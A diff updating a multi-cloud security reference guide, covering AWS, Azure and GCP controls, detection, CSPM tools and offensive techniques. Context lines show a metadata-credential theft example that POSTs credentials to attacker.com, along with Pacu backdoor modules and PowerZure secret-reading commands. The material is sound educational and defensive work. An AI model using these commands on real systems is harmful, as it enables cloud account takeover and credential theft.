@@ -17,7 +17,7 @@ Intermediate to advanced
 </td></tr>
 <tr><th scope="row" align="left" valign="top">Reading time</th><td>
 
-About 33 min (7,585 words at 230 words a minute)
+About 36 min (8,170 words at 230 words a minute)
 
 </td></tr>
 <tr><th scope="row" align="left" valign="top">Read this when</th><td>
@@ -47,7 +47,7 @@ You need to look up an AWS/Azure/GCP security control or its configuration, you 
 </td></tr>
 <tr><th scope="row" align="left" valign="top">Last corrected</th><td>
 
-2026-10-01, PCI DSS version updated to v4.0.1 in one line ([#63](https://github.com/TeamStarWolf/TeamStarWolf/pull/63))
+2026-12-02, AWS security-group / NACL defaults, CloudTrail event-history retention, GCP VPC Service Controls scope, GCP Data Access and Policy Denied audit-log defaults, SC-500 (replacing the retired AZ-500) and other current cert codes, provider service renames and retirements, corrected CSPM/tool syntax, and the FedRAMP 20x / Rev5 authorization model ([#481](https://github.com/TeamStarWolf/TeamStarWolf/pull/481))
 
 </td></tr>
 <tr><th scope="row" align="left" valign="top">Last reviewed</th><td>
@@ -248,14 +248,14 @@ CloudTrail records API calls (management events and data events).
 
 | Event Type | Description | Default |
 |---|---|---|
-| Management Events | Control plane (CreateBucket, RunInstances, etc.) | Enabled (free for first copy) |
+| Management Events | Control plane (CreateBucket, RunInstances, etc.) | Event history keeps the last 90 days of management events per Region at no cost; create a trail for longer retention or cross-account aggregation (CloudTrail Lake event data stores are no longer open to new customers as of May 31, 2026) |
 | Data Events | Data plane (S3 GetObject, Lambda Invoke, DynamoDB operations) | Disabled (extra cost) |
 | Insights Events | Unusual API activity detection | Disabled (extra cost) |
 
 ```bash
 # Look up events (past 90 days in console)
 aws cloudtrail lookup-events --lookup-attributes AttributeKey=EventName,AttributeValue=ConsoleLogin
-# Query with CloudTrail Lake (SQL)
+# Query with CloudTrail Lake (SQL; existing event data stores only -- Lake closed to new customers May 31, 2026)
 aws cloudtrail start-query --query-statement "SELECT * FROM EDS_ID WHERE eventName='AssumeRole' AND errorCode IS NOT NULL"
 ```
 
@@ -280,15 +280,15 @@ Finding categories and examples:
 | Behavior | `Behavior:EC2/NetworkPortUnusual` | Unusual network port activity |
 | CryptoCurrency | `CryptoCurrency:EC2/BitcoinTool.B` | Mining tool communication |
 | Discovery | `Discovery:S3/MaliciousIPCaller` | S3 enumeration from malicious IP |
-| Exfiltration | `Exfiltration:S3/ObjectRead.Unusual` | Unusual S3 read activity |
+| Exfiltration | `Exfiltration:S3/AnomalousBehavior` | Unusual S3 data-event activity |
 | Impact | `Impact:EC2/WinRMBruteForce` | Brute force attack |
-| InitialAccess | `InitialAccess:IAM/AnomalousBehavior` | Anomalous IAM console login |
-| Persistence | `Persistence:IAM/UserCreated` | New IAM user created |
+| InitialAccess | `InitialAccess:IAMUser/AnomalousBehavior` | Anomalous IAM API behaviour |
+| Persistence | `Persistence:IAMUser/AnomalousBehavior` | Anomalous persistence-related IAM behaviour |
 | Policy | `Policy:S3/BucketPublicAccessGranted` | S3 made public |
-| PrivilegeEscalation | `PrivilegeEscalation:IAM/AnomalousBehavior` | Suspicious permission escalation |
-| Recon | `Recon:IAM/MaliciousIPCaller` | IAM enumeration from malicious IP |
+| PrivilegeEscalation | `PrivilegeEscalation:IAMUser/AnomalousBehavior` | Suspicious permission escalation |
+| Recon | `Recon:IAMUser/MaliciousIPCaller` | IAM enumeration from malicious IP |
 | Stealth | `Stealth:IAMUser/CloudTrailLoggingDisabled` | CloudTrail disabled |
-| UnauthorizedAccess | `UnauthorizedAccess:IAM/ConsoleLoginSuccess.B` | Unusual console login |
+| UnauthorizedAccess | `UnauthorizedAccess:IAMUser/ConsoleLoginSuccess.B` | Unusual console login |
 
 GuardDuty data sources: VPC Flow Logs, DNS query logs, CloudTrail management events, CloudTrail S3 data events (S3 Protection), EKS audit logs (EKS Protection), Lambda network activity (Lambda Protection), RDS login activity, Runtime monitoring (EC2/ECS/EKS agent-based)
 
@@ -296,11 +296,11 @@ GuardDuty data sources: VPC Flow Logs, DNS query logs, CloudTrail management eve
 
 ### 1.6 Security Hub
 
-Aggregates findings from GuardDuty, Inspector, Macie, IAM Access Analyzer, Firewall Manager, and third-party tools. Evaluates against security standards.
+Aggregates findings from GuardDuty, Inspector, Macie, IAM Access Analyzer, Firewall Manager, and third-party tools. Evaluates against security standards. (The posture-management service is now branded AWS Security Hub CSPM, distinct from the newer unified AWS Security Hub.)
 
 Supported standards:
 - AWS Foundational Security Best Practices (FSBP): AWS-specific controls
-- CIS AWS Foundations Benchmark: v1.2, v1.4, v3.0, v5.0 (Security Hub added v5.0 support Oct 2025; CIS's latest published release is v7.0.0)
+- CIS AWS Foundations Benchmark: v1.2, v1.4, v3.0, v5.0 (Security Hub added v5.0 support Oct 2025; CIS's latest published release is v7.1.0, Sep 2026)
 - PCI DSS: v3.2.1, v4.0.1 (v4.0 retired Dec 2024; v4.0.1 is the only active version)
 - NIST SP 800-53: Rev 5
 - SOC 2
@@ -313,7 +313,7 @@ Finding format: AWS Security Finding Format (ASFF), a standardized JSON schema.
 
 Detective: Graph-based investigation tool. Analyzes VPC Flow Logs, CloudTrail, GuardDuty findings. Builds behavior baselines. Use for: pivot analysis, IP/role activity summaries, GuardDuty finding investigation.
 
-Macie: ML-based sensitive data discovery in S3. Detects PII (names, SSNs, credit cards, credentials). Creates findings with severity. Managed data identifiers (100+ built-in) + custom data identifiers (regex + keywords).
+Macie: ML-based sensitive data discovery in S3. Detects PII (names, SSNs, credit cards, credentials). Creates findings with severity. Managed data identifiers (a large, growing built-in set) + custom data identifiers (regex + keywords).
 
 Inspector v2: Vulnerability management for EC2, Lambda, and ECR.
 - EC2: OS package vulnerabilities (CVE database), network reachability
@@ -331,7 +331,7 @@ AWS WAF v2:
 - Rule groups: reusable rule collections (AWS Managed, marketplace, custom)
 - Rule types: rate-based, regex match, SQL injection match, XSS match, geo match, IP set, byte match, size constraint
 - AWS Managed Rule Groups: Core Rule Set (CRS), Known Bad Inputs, SQL database, Linux, POSIX, PHP, WordPress, IP reputation, Bot Control, Account Takeover Prevention (ATP), Fraud Control - Account Creation Fraud Prevention (ACFP)
-- Logging: to CloudWatch Logs, S3, Kinesis Data Firehose
+- Logging: to CloudWatch Logs, S3, Amazon Data Firehose (formerly Kinesis Data Firehose)
 
 Shield Standard (automatic, free): L3/L4 DDoS protection for all AWS customers.
 
@@ -349,7 +349,7 @@ Shield Advanced (paid): Enhanced L3/L4/L7 protection, Shield Response Team (SRT)
 | Statefulness | Stateful (return traffic auto-allowed) | Stateless (explicit inbound+outbound rules) |
 | Rules | Allow only | Allow and Deny |
 | Evaluation | All rules evaluated | Rules evaluated in order (lowest number first) |
-| Default | Deny all inbound, allow all outbound | Allow all in/out |
+| Default | Custom SG: no inbound rules, all outbound allowed; the default VPC SG also allows inbound from itself | Default NACL allows all in/out; a new custom NACL denies all until you add rules |
 
 #### VPC Flow Logs
 
@@ -442,7 +442,7 @@ curl http://169.254.169.254/latest/meta-data/iam/security-credentials/AdminRole 
 curl -X POST https://attacker.com/creds -d @/tmp/creds'
 ```
 
-Other PassRole vectors: CloudFormation (cfn:CreateStack), Glue (glue:CreateJob), SageMaker (sagemaker:CreateTrainingJob), CodeBuild (codebuild:CreateProject), ECS (ecs:RegisterTaskDefinition + ecs:RunTask), Data Pipeline (datapipeline:CreatePipeline)
+Other PassRole vectors: CloudFormation (cfn:CreateStack), Glue (glue:CreateJob), SageMaker (sagemaker:CreateTrainingJob), CodeBuild (codebuild:CreateProject), ECS (ecs:RegisterTaskDefinition + ecs:RunTask), Data Pipeline (datapipeline:CreatePipeline, existing customers only)
 
 #### Additional Escalation Paths
 
@@ -450,7 +450,7 @@ Other PassRole vectors: CloudFormation (cfn:CreateStack), Glue (glue:CreateJob),
 sts:AssumeRole → assume any role listed in trust policy
 iam:UpdateAssumeRolePolicy → modify trust policy to add self as principal
 iam:CreateRole + iam:AttachRolePolicy → create new admin role, assume it
-codestar:CreateProject → creates roles with elevated permissions
+codestar:CreateProject → creates roles with elevated permissions  (historical: AWS discontinued support for creating and viewing AWS CodeStar projects on 31 July 2024, per AWS's CodeStar page; existing resources were unaffected)
 ```
 
 ---
@@ -587,7 +587,7 @@ run iam__enum_permissions                    # Enumerate caller permissions
 run iam__enum_users_roles_policies_groups    # Enumerate all IAM entities
 run iam__privesc_scan                        # Scan for privilege escalation paths
 run ec2__enum                               # Enumerate EC2 instances, SGs, VPCs
-run s3__enum                                # Enumerate S3 buckets + ACLs
+run s3__enum                                # Enumerate S3 buckets + ACLs (Pacu has no s3__enum module as of v1.7.0 / commit 7dd34aa)
 run iam__backdoor_users_keys                # Create backdoor access keys
 run lambda__backdoor_new_roles              # Backdoor new roles via event bridge
 run cloudtrail__download_event_history      # Download CloudTrail events
@@ -659,7 +659,7 @@ Conditions:
 Grant Controls:
 - Require MFA
 - Require device to be marked as compliant (Intune)
-- Require hybrid Azure AD joined device
+- Require Microsoft Entra hybrid joined device
 - Require approved client app
 - Require app protection policy
 - Require password change (for risky users)
@@ -668,7 +668,7 @@ Grant Controls:
 Session Controls:
 - Sign-in frequency (re-authentication interval)
 - Persistent browser session (disable "Stay signed in")
-- Cloud app security: real-time monitoring
+- Conditional Access App Control (real-time session monitoring)
 - Disable resilience defaults
 
 Common CA policy patterns:
@@ -780,16 +780,16 @@ Workload Protections (Defender Plans):
 
 | Plan | Coverage |
 |---|---|
-| Defender for Servers | P1: EDR integration; P2: Vulnerability assessment, JIT VM access, adaptive controls |
+| Defender for Servers | P1: EDR integration; P2: Vulnerability assessment, JIT VM access, file integrity monitoring (adaptive application controls were retired in Aug 2024) |
 | Defender for Containers | Container registries, Kubernetes clusters, container images |
 | Defender for Storage | Malware scanning, sensitive data detection, activity anomalies |
 | Defender for SQL | Azure SQL, SQL on VM, Synapse: threat detection + vulnerability assessment |
 | Defender for App Service | Web app threats, dangling DNS detection |
 | Defender for Key Vault | Unusual access patterns, suspicious operations |
 | Defender for Resource Manager | ARM layer attacks, Azure management API anomalies |
-| Defender for DNS | DNS-based attacks, suspicious DNS queries |
+| Defender for DNS (legacy) | DNS-based attacks; for new subscriptions these alerts come with Defender for Servers Plan 2 |
 | Defender for APIs | API discovery, threat detection, posture |
-| Defender for DevOps | Code scanning, IaC scanning, secret scanning in pipelines |
+| DevOps security (formerly Defender for DevOps) | Code, IaC and secret-scanning findings across connected repos |
 
 JIT VM Access (Defender for Servers P2):
 - Locks down management ports (RDP 3389, SSH 22, WinRM 5985/5986) with NSG deny rules
@@ -832,16 +832,17 @@ Effects (in evaluation order):
 
 | Effect | Description |
 |---|---|
-| Disabled | Policy rule ignored |
-| Audit | Logs non-compliant resources, no enforcement |
-| AuditIfNotExists | Audit if related resource doesn't exist |
+| Disabled | Policy rule ignored (checked first) |
 | Append | Add fields to resource request |
 | Modify | Add/replace/remove tags/properties |
-| Deny | Block non-compliant resource creation/modification |
-| DenyAction | Block specific resource actions (e.g., delete) |
-| DeployIfNotExists | Deploy related resource if not present (e.g., deploy diagnostic settings) |
+| Deny | Block non-compliant resource creation/modification (evaluated before Audit to avoid double logging) |
+| Audit | Logs non-compliant resources, no enforcement |
+| Manual | Compliance state set manually (attestation) |
+| AuditIfNotExists | Audit if related resource doesn't exist (also re-evaluated after the Resource Provider returns success) |
+| DenyAction | Block specific resource actions (e.g., delete); evaluated last in the pre-provider sequence |
+| DeployIfNotExists | Deploy related resource if not present (e.g., deploy diagnostic settings); evaluated after the Resource Provider returns success |
 
-Initiative: Collection of policies assigned together (e.g., Azure Security Benchmark initiative).
+Initiative: Collection of policies assigned together (e.g., the Microsoft cloud security benchmark initiative, formerly Azure Security Benchmark).
 
 ---
 
@@ -859,11 +860,11 @@ Key types: RSA (2048/3072/4096-bit), EC (P-256/P-384/P-521/SECP256K1), oct-HSM (
 
 Key operations: encrypt, decrypt, wrapKey, unwrapKey, sign, verify, import, backup, restore, rotate, release (Secure Key Release for confidential computing).
 
-Certificate management: Auto-renewal with DigiCert/GlobalSign/Let's Encrypt integration.
+Certificate management: Auto-renewal with integrated CAs (DigiCert and GlobalSign).
 
 ---
 
-### 3.7 Managed Identities & Azure AD Connect
+### 3.7 Managed Identities & Microsoft Entra Connect (formerly Azure AD Connect)
 
 System-assigned Managed Identity: Tied to resource lifecycle. Created/deleted with the resource. Cannot be shared.
 
@@ -883,7 +884,7 @@ credential = ManagedIdentityCredential()
 client = SecretClient(vault_url="https://myvault.vault.azure.net/", credential=credential)
 ```
 
-Azure AD Connect security:
+Microsoft Entra Connect security:
 - Runs on-premises, syncs AD to Entra ID
 - Password Hash Sync (PHS): Hash of hash synced to cloud: attacker with AD Connect access can extract NTLM hashes or perform DCSync equivalent
 - Pass-through Authentication (PTA): Auth agent on-prem processes auth: compromise of PTA agent = ability to authenticate as any user
@@ -1019,7 +1020,7 @@ Prevention:
 
 ### 4.5 PRT Attacks (Pass-the-PRT)
 
-Primary Refresh Token (PRT): Long-lived token (14 days) issued to devices registered/joined to Entra ID. Used to obtain access tokens for any app without MFA re-prompt.
+Primary Refresh Token (PRT): Long-lived token (valid for 90 days, continuously renewed while the device is in active use) issued to devices registered/joined to Entra ID. Used to obtain access tokens for any app without MFA re-prompt.
 
 Attack methods:
 1. Chrome SSO abuse: Chrome uses PRT cookie (`x-ms-RefreshTokenCredential`) automatically for Microsoft sites. If attacker has local code execution on the device, can extract this cookie.
@@ -1100,7 +1101,7 @@ Import-Module PowerZure.ps1
 Get-AzureTargets                 # List high-value targets (VMs, SPs, etc.)
 Get-AzureADUsers                 # List all AAD users
 Get-AzureRoleAssignments         # List all role assignments
-Get-AzureRunAsAccounts           # Find Automation RunAs accounts (legacy, deprecated)
+Get-AzureRunAsAccounts           # Find Automation RunAs accounts (retired 30 September 2023)
 Get-AzureKeyVaultContent         # Read Key Vault secrets/keys
 Get-AzureStorageContent          # List storage account contents
 # Code execution
@@ -1181,11 +1182,11 @@ Security Command Center, Cloud Armor, VPC Service Controls, VM Manager, Binary A
 
 | Type | Description | Example |
 |---|---|---|
-| Primitive roles | Legacy, coarse-grained (project-level) | roles/viewer, roles/editor, roles/owner |
+| Legacy basic roles (originally primitive roles) | Coarse-grained, project-level; still actively maintained. Google's current basic roles are Admin (roles/admin), Writer (roles/writer) and Reader (roles/reader) | roles/owner, roles/editor, roles/viewer |
 | Predefined roles | Service-specific curated roles | roles/storage.objectViewer, roles/bigquery.dataEditor |
 | Custom roles | User-defined granular roles | Organization or project scope |
 
-Primitive roles should not be used in production; they grant broad permissions across all services.
+Basic roles carry thousands of permissions across all Google Cloud services; this covers both the current Admin/Writer/Reader roles and the legacy Owner/Editor/Viewer (originally primitive) roles. In production, do not grant basic roles unless there is no alternative; prefer the most limited predefined or custom roles instead. In staging or test environments, Google prefers the Admin, Writer and Reader roles over the legacy basic roles.
 
 #### IAM Policy Binding Structure
 
@@ -1291,7 +1292,7 @@ Key constraints:
 VPC Service Controls (VPC-SC) create security perimeters around GCP resources to prevent data exfiltration.
 
 Key concepts:
-- Service perimeter: Logical boundary around GCP projects. Resources inside cannot be accessed from outside (by default).
+- Service perimeter: Logical boundary around GCP projects that restricts cross-perimeter access to supported Google-managed services; define approved ingress and egress rules deliberately. It adds a layer to, and does not replace, least-privilege IAM and network controls.
 - Restricted services: APIs protected by the perimeter (e.g., storage.googleapis.com, bigquery.googleapis.com)
 - Access levels: Conditions that define trusted contexts (IP ranges, device state, identity)
 - Ingress/Egress policies: Fine-grained rules for cross-perimeter access
@@ -1319,9 +1320,9 @@ Dry-run mode: Test perimeter changes without enforcement; it generates audit log
 
 ---
 
-### 5.4 BeyondCorp Enterprise & Cloud Armor
+### 5.4 Chrome Enterprise Premium (formerly BeyondCorp Enterprise) & Cloud Armor
 
-BeyondCorp Enterprise: Google's Zero Trust access solution for enterprise applications.
+Chrome Enterprise Premium (formerly BeyondCorp Enterprise): Google's Zero Trust access solution for enterprise applications.
 - Context-aware access based on user identity + device posture
 - Integration with Chrome browser for endpoint verification
 - Certificate-based access for non-HTTP applications
@@ -1397,9 +1398,9 @@ Log types:
 | Type | Description | Default |
 |---|---|---|
 | Admin Activity | Admin operations (write operations on metadata/configuration) | Always enabled, cannot disable |
-| Data Access | Data plane operations (read metadata, read/write user data) | Disabled by default (enable per service) |
+| Data Access | Data plane operations (read metadata, read/write user data) | Disabled by default for most services (enable per service); BigQuery Data Access logs are enabled by default, and Google's Data Access configuration docs state they can't be disabled |
 | System Event | Google system operations | Always enabled |
-| Policy Denied | Requests denied by VPC-SC or org policy | Enabled when VPC-SC active |
+| Policy Denied | Requests denied by a security policy (documented examples are VPC Service Controls denials) | Generated by default; cannot be disabled, but sink exclusion filters can stop them being stored where responders query |
 
 ```bash
 # Query audit logs (gcloud)
@@ -1437,7 +1438,7 @@ Binary Authorization (GKE):
 ```yaml
 # Binary Authorization policy
 admissionWhitelistPatterns:
-- namePattern: "gcr.io/google_containers/*"
+- namePattern: "us-docker.pkg.dev/my-project/system-images/*"   # Artifact Registry (Container Registry gcr.io shut down 18 Mar 2025)
 defaultAdmissionRule:
   evaluationMode: REQUIRE_ATTESTATION
   enforcementMode: ENFORCED_BLOCK_AND_AUDIT_LOG
@@ -1519,7 +1520,7 @@ ScoutSuite finding categories: IAM, EC2/Compute, S3/Storage, RDS/Database, Cloud
 
 ### 6.2 Prowler v3+
 
-Open-source cloud security tool with 300+ checks per cloud.
+Open-source cloud security tool with hundreds of checks per provider (thousands across all supported providers).
 
 ```bash
 # Install
@@ -1529,9 +1530,8 @@ pip install prowler
 # AWS scan
 prowler aws                                          # All checks
 prowler aws -c iam_root_access_key_enabled          # Specific check
-prowler aws -g cis_1.4_aws                          # CIS 1.4 benchmark group
-prowler aws --compliance cis_1.4_aws               # Compliance mode
-prowler aws -M csv json html                        # Multiple output formats
+prowler aws --compliance cis_1.4_aws               # Compliance mode (run --list-compliance for available frameworks)
+prowler aws -M csv json-ocsf html                   # Multiple output formats
 prowler aws --output-directory ./results
 prowler aws --list-checks                           # List all available checks
 prowler aws --filter-region us-east-1 eu-west-1    # Specific regions only
@@ -1548,12 +1548,10 @@ prowler gcp --credentials-file /path/to/key.json
 prowler gcp --project-ids PROJECT1 PROJECT2
 prowler gcp --compliance cis_2.0_gcp
 
-# Compliance frameworks supported:
-# AWS: CIS 1.4/1.5/2.0, PCI DSS 3.2.1/4.0, HIPAA, NIST 800-53, SOC2, ISO27001, FedRAMP, ENS, GDPR
-# Azure: CIS 1.4/1.5/2.0, MITRE ATT&CK, ENS
-# GCP: CIS 1.2/1.3/2.0, MITRE ATT&CK
+# Compliance frameworks supported (run `prowler <provider> --list-compliance` for the current set and versions):
+# CIS (multiple versions per provider), PCI DSS, HIPAA, NIST 800-53, NIST CSF, SOC2, ISO 27001, FedRAMP, CISA, MITRE ATT&CK, GDPR, ENS
 
-# Output formats: CSV, JSON, JSON-OCSF, HTML
+# Output formats (-M / --output-formats): csv, json-asff, json-ocsf, html, sarif
 # Integration: AWS Security Hub, S3, Slack, Jira
 ```
 
@@ -1571,7 +1569,7 @@ pip install -r requirements.txt
 python cloudmapper.py collect --account ACCOUNT_NAME
 
 # Generate network graph
-python cloudmapper.py prepare --account ACCOUNT_NAME
+python cloudmapper.py prepare --account ACCOUNT_NAME   # Note: the prepare/webserver visualization is no longer maintained
 python cloudmapper.py webserver          # Opens http://localhost:8000
 
 # Generate report
@@ -1608,13 +1606,14 @@ steampipe service start
 steampipe query
 
 # Example queries
-steampipe query "select name, public_access_block_enabled from aws_s3_bucket where public_access_block_enabled = false"
-steampipe query "select name, admin_enabled from azure_key_vault where admin_enabled = true"
-steampipe query "select name, member from gcp_project_iam_binding where role = 'roles/owner' and member like 'allUsers%'"
+steampipe query "select name, block_public_acls, block_public_policy from aws_s3_bucket where not block_public_acls or not block_public_policy"   # steampipe-plugin-aws v1.38.1
+steampipe query "select name, soft_delete_enabled from azure_key_vault where not soft_delete_enabled"   # steampipe-plugin-azure v1.19.1
+steampipe query "select p->>'role' as role, entity from gcp_iam_policy, jsonb_array_elements(bindings) as p, jsonb_array_elements_text(p->'members') as entity where entity = 'allUsers' and split_part(p->>'role','/',2) = 'owner'"   # steampipe-plugin-gcp v1.15.0
 
-# Run benchmarks (CIS, PCI, etc.)
-steampipe check benchmark.cis_v150  # AWS CIS 1.5.0
-steampipe check all --output html > report.html
+# Benchmarks moved to Powerpipe in Steampipe v1.0.0 (Oct 2024); the `steampipe check` command was removed.
+# With Steampipe running as the data source (steampipe service start) and the AWS Compliance mod installed:
+powerpipe benchmark run aws_compliance.benchmark.cis_v300             # AWS CIS 3.0.0
+powerpipe benchmark run aws_compliance.benchmark.cis_v300 --output html > report.html
 
 # Power query: join across clouds
 steampipe query "
@@ -1635,9 +1634,10 @@ pip install cartography
 
 # Configure Neo4j (requires running instance)
 # Run data collection
+export NEO4J_PASSWORD="your-password"
 cartography --neo4j-uri bolt://localhost:7687 \
   --neo4j-user neo4j \
-  --neo4j-password password \
+  --neo4j-password-env-var NEO4J_PASSWORD \
   --aws-sync-all-profiles           # Sync all configured AWS profiles
 
 # Query attack paths in Neo4j
@@ -1660,7 +1660,7 @@ Intentionally vulnerable environments for security training.
 
 CloudGoat (Rhino Security Labs, AWS):
 ```bash
-pip install cloudgoat
+pipx install cloudgoat
 cloudgoat config profile default
 cloudgoat create vulnerable_cognito    # Deploys vulnerable scenario
 cloudgoat list                          # List available scenarios
@@ -1691,11 +1691,11 @@ python cloud_enum.py -k target -l wordlist.txt -t 50  # Custom wordlist, 50 thre
 # Finds: S3 buckets, Azure blobs, Azure websites, GCP buckets, GCP Firebase, etc.
 ```
 
-S3Scanner: S3 bucket security scanner.
+S3Scanner: S3 bucket security scanner (Go rewrite, v3.x).
 ```bash
-pip install s3scanner
-s3scanner scan --bucket target-bucket-name
-s3scanner scan --bucket-file buckets.txt
+go install -v github.com/sa7mon/s3scanner@latest   # also brew/apt/docker; the pip package was the 2.x line only
+s3scanner -bucket target-bucket-name
+s3scanner -bucket-file buckets.txt
 ```
 
 GCPBucketBrute: GCP Cloud Storage bucket enumeration.
@@ -1828,7 +1828,7 @@ permissions:
   contents: read
 
 steps:
-  - uses: aws-actions/configure-aws-credentials@v4
+  - uses: aws-actions/configure-aws-credentials@v6
     with:
       role-to-assume: arn:aws:iam::123456789012:role/GitHubActionsRole
       aws-region: us-east-1
@@ -1840,7 +1840,7 @@ steps:
 aws iam create-open-id-connect-provider \
   --url https://token.actions.githubusercontent.com \
   --client-id-list sts.amazonaws.com \
-  --thumbprint-list 6938fd4d98bab03faadb97b34396831e3780aea1
+  --thumbprint-list 6938fd4d98bab03faadb97b34396831e3780aea1  # fallback only: AWS verifies the IdP via its trusted root CAs and uses this thumbprint only if the IdP certificate is not signed by one of them
 
 # Trust policy for the role
 {
@@ -1858,7 +1858,7 @@ GCP OIDC/WIF: (See Section 5.1)
 
 Azure OIDC:
 ```yaml
-- uses: azure/login@v2
+- uses: azure/login@v3
   with:
     client-id: ${{ secrets.AZURE_CLIENT_ID }}
     tenant-id: ${{ secrets.AZURE_TENANT_ID }}
@@ -1911,7 +1911,7 @@ Condition: @Resource[Microsoft.Storage/storageAccounts/blobServices/containers/b
 
 | Pattern | Implementation |
 |---|---|
-| AWS SSO Permission Sets + IAM Identity Center | Users request elevated access via approval workflow; time-limited assignment |
+| IAM Identity Center Permission Sets (formerly AWS SSO) | Users request elevated access via approval workflow; time-limited assignment |
 | PIM for Azure RBAC | Eligible assignment + activation with approval/MFA |
 | GCP PAM (Privileged Access Manager) | GA feature for JIT grants to GCP principals |
 | Custom Lambda + Slack Bot | Slack command -> Lambda -> AssumeRole for limited time, revoke on schedule |
@@ -1992,7 +1992,7 @@ gcloud recommender recommendations list \
   --project=my-project
 
 # Apply a recommendation
-gcloud recommender recommendations mark-claimed RECOMMENDATION_ID \
+gcloud recommender recommendations mark-claimed RECOMMENDATION_ID --etag=ETAG \
   --project=my-project --location=global \
   --recommender=google.iam.policy.Recommender
 ```
@@ -2071,7 +2071,7 @@ TLS enforcement patterns:
 
 AWS: Bucket policy `aws:SecureTransport: false` -> Deny. API Gateway: require TLS 1.2+. CloudFront: minimum TLS 1.2 policy. RDS: `rds.force_ssl=1` for PostgreSQL, `require_secure_transport=ON` for MySQL.
 
-GCP: Load balancers enforce HTTPS. Cloud SQL: `requireSsl: true`. `constraints/compute.requireSslCertificates` org policy.
+GCP: Load balancers enforce HTTPS. Cloud SQL: `requireSsl: true`. `constraints/compute.requireSslPolicy` org policy (requires target HTTPS/SSL proxies to specify an SSL policy).
 
 Azure: Storage: `supportsHttpsTrafficOnly: true`. SQL: `sslEnforcement: Enabled`. App Service: HTTPS Only setting. TLS minimum version configurable (require 1.2).
 
@@ -2080,7 +2080,7 @@ Azure: Storage: `supportsHttpsTrafficOnly: true`. SQL: `sslEnforcement: Enabled`
 ### 8.3 Data Classification
 
 Amazon Macie:
-- Managed data identifiers: SSN, credit card, driver's license, passport, ABA routing, AWS credentials, private keys, medical terms (200+ types)
+- Managed data identifiers across credentials (private keys, AWS secret access keys), financial (credit card, bank account/ABA routing numbers), and personal data (PHI such as medical IDs; PII such as SSN, driver's license, passport); AWS documents a large, growing set rather than a fixed count
 - Custom data identifiers: regex + maximum match distance + keywords + ignore words
 - Sensitivity score per S3 bucket (0-100)
 
@@ -2094,15 +2094,15 @@ aws macie2 create-classification-job \
 ```
 
 GCP DLP API (Sensitive Data Protection):
-- 150+ built-in infoTypes: PERSON_NAME, EMAIL_ADDRESS, PHONE_NUMBER, CREDIT_CARD_NUMBER, US_SOCIAL_SECURITY_NUMBER, IBAN_CODE, etc.
+- A large, growing set of built-in infoTypes (Google adds detectors periodically; query the latest via the `infoTypes.list` API): PERSON_NAME, EMAIL_ADDRESS, PHONE_NUMBER, CREDIT_CARD_NUMBER, US_SOCIAL_SECURITY_NUMBER, IBAN_CODE, etc.
 - Custom infoTypes: word lists, regex, stored infoTypes
 - Actions: inspect (find), de-identify (redact/mask/tokenize/encrypt), risk analysis (statistical properties)
 
 ```bash
-gcloud dlp jobs create content-inspect \
-  --location us-central1 \
-  --inspect-config '{"infoTypes":[{"name":"EMAIL_ADDRESS"},{"name":"CREDIT_CARD_NUMBER"}]}' \
-  --storage-config '{"cloudStorageOptions":{"fileSet":{"url":"gs://my-bucket/**"}}}'
+# gcloud has no 'dlp jobs create' subcommand (only 'gcloud alpha dlp' with cancel/delete/describe/list).
+# Start an inspection job with the DLP API method projects.locations.dlpJobs.create (or the Cloud console):
+#   POST .../v2/projects/PROJECT/locations/us-central1/dlpJobs  with inspectConfig.infoTypes EMAIL_ADDRESS and CREDIT_CARD_NUMBER
+#   and storageConfig.cloudStorageOptions.fileSet.url gs://my-bucket/**
 ```
 
 Microsoft Purview (formerly AIP):
@@ -2140,19 +2140,19 @@ Azure SQL:
 - TDE (Transparent Data Encryption): Encrypts database files at rest (enabled by default)
 - Always Encrypted: Column-level encryption: keys never leave client; SQL Server never sees plaintext
 - Dynamic Data Masking: Obfuscates sensitive data for non-privileged users (partial/full masking)
-- Azure AD authentication: MFA-capable, no passwords in connection strings
+- Microsoft Entra authentication (formerly Azure AD authentication): MFA-capable, no passwords in connection strings
 - Ledger tables: Immutable, append-only tables with cryptographic verification
 
 ---
 
 ### 8.5 Object Storage Exposure Assessment
 
-S3Scanner:
+S3Scanner (v3.x):
 ```bash
-pip install s3scanner
-s3scanner scan --bucket target-bucket       # Check single bucket
-s3scanner scan --bucket-file buckets.txt    # Check list
-s3scanner dump --bucket target-bucket       # List contents of accessible bucket
+go install -v github.com/sa7mon/s3scanner@latest
+s3scanner -bucket target-bucket             # Check single bucket
+s3scanner -bucket-file buckets.txt          # Check list
+s3scanner -bucket target-bucket -enumerate  # Enumerate objects in an accessible bucket
 ```
 
 GCPBucketBrute:
@@ -2361,14 +2361,14 @@ Detection categories (MITRE ATT&CK for Cloud):
 
 ### 9.6 CIS Benchmarks for Cloud
 
-CIS AWS Foundations Benchmark (current: v7.0.0, Apr 2026; section list below reflects the v3.0 structure):
+CIS AWS Foundations Benchmark (current: v7.1.0, Sep 2026; section list below reflects the v3.0 structure):
 - Section 1: IAM (MFA, access keys, password policy, support role)
 - Section 2: Storage (S3 encryption, public access block, CloudTrail log encryption)
 - Section 3: Logging (CloudTrail multi-region, log validation, CloudWatch metrics/alarms)
 - Section 4: Monitoring (unauthorized API calls, console login without MFA, root usage, IAM changes, etc.)
 - Section 5: Networking (default SG blocks all, no VPC peering to 0.0.0.0/0)
 
-CIS Azure Foundations Benchmark (current: v6.0.0, Apr 2026; section list below reflects the v2.0 structure):
+CIS Azure Foundations Benchmark (current: v7.0.0, Oct 2026; section list below reflects the v2.0 structure):
 - Section 1: IAM (MFA, no guest users, no custom subscriptions with admin, privileged roles review)
 - Section 2: Defender for Cloud (plans, email notifications, auto-provisioning)
 - Section 3: Storage (secure transfer, public access, encryption)
@@ -2378,7 +2378,7 @@ CIS Azure Foundations Benchmark (current: v6.0.0, Apr 2026; section list below r
 - Section 7: VM (endpoint protection, OS disk encryption)
 - Section 8: Key Vault (purge protection, soft delete, logging, key/secret/cert expiry)
 
-CIS GCP Foundation Benchmark (current: v5.0.0, May 2026; section list below reflects the v3.0 structure):
+CIS GCP Foundation Benchmark (current: v5.0.1, Nov 2026; section list below reflects the v3.0 structure):
 - Section 1: IAM (service account keys, SA admin, SA account user, KMS separation)
 - Section 2: Logging (audit logs all services, log metric filters + alerts)
 - Section 3: Networking (default firewall, SSH/RDP from internet, no default network)
@@ -2483,7 +2483,7 @@ aws ecr put-registry-scanning-configuration \
 
 # Image signing with Notation (AWS Signer)
 aws signer put-signing-profile --profile-name my-profile \
-  --platform-id AmazonECS-docker-linux-x86
+  --platform-id Notation-OCI-SHA384-ECDSA
 
